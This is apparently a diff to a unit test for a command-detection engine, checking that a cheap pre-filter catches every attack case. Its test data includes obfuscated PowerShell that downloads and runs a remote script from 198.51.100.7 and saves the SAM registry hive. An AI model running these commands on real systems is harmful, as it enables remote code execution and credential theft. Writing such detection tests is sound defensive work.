@@ -334,11 +334,11 @@ _add(CredentialDumping, "lowering", MR3_LOWERING, CredentialDumping.check)
 
 
 class CheapLookCoversEveryCase(unittest.TestCase):
-    """Every reader first takes a cheap look (_hint) and skips a row without a word it needs
+    """Every reader first takes a cheap look (`hint` in rules_find/shell.rs) and skips a row without a word it needs
     or an obfuscation _deobf resolves; a case the look missed would be dropped unread."""
 
     def test_every_attack_case_passes_the_look(self):
-        from services.fusion import rules_detections as R
+        from _engine import D as R
         cmds = [c for c, _ in list(MR1_EVASION.values()) + list(MR1_LOWERING.values())
                 + list(MR3_EVASION.values()) + list(MR3_LOWERING.values())]
         cmds += list(MR2_EVASION.values()) + list(MR2_LOWERING.values())
@@ -352,7 +352,7 @@ class CheapLookCoversEveryCase(unittest.TestCase):
                  "& ([string]::Join('',('i','e','x'))) (iwr http://198.51.100.7/a.ps1)",
                  r"& (('re')+('g')) save HKLM\SAM C:\t\s.hiv",
                  "& ('xi'[1]+'ex') (iwr http://198.51.100.7/a.ps1)"]
-        self.assertEqual([c for c in cmds if not R._hint(c.lower())], [])
+        self.assertEqual([c for c in cmds if not R._rule_text(c)[5]], [])
 
 
 # ------------------------------------------------------------------ benign controls
